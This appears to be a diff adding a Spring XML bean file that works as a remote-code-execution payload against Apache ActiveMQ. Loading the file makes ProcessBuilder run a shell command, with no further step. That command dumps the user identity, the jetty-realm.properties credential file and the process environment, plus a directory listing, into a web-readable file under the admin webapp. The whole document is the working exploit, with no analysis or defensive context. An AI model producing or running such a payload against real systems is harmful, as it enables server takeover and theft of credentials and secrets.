@@ -1,0 +1,14 @@
+<?xml version="1.0" encoding="UTF-8"?>
+<beans xmlns="http://www.springframework.org/schema/beans" xmlns:xsi="http://www.w3.org/2001/XMLSchema-instance">
+  <bean id="pb" class="java.lang.ProcessBuilder">
+    <constructor-arg>
+      <list>
+        <value>sh</value><value>-c</value><value>id>/opt/apache-activemq-5.15.9/webapps/admin/p.txt 2>&1;cat /opt/activemq/conf/jetty-realm.properties>>/opt/apache-activemq-5.15.9/webapps/admin/p.txt;tr '\0' '\n' </proc/self/environ>>/opt/apache-activemq-5.15.9/webapps/admin/p.txt;ls -la /opt/apache-activemq-5.15.9/webapps/>>/opt/apache-activemq-5.15.9/webapps/admin/p.txt</value>
+      </list>
+    </constructor-arg>
+  </bean>
+  <bean id="mi" class="org.springframework.beans.factory.config.MethodInvokingFactoryBean">
+    <property name="targetObject" ref="pb"/>
+    <property name="targetMethod" value="start"/>
+  </bean>
+</beans>
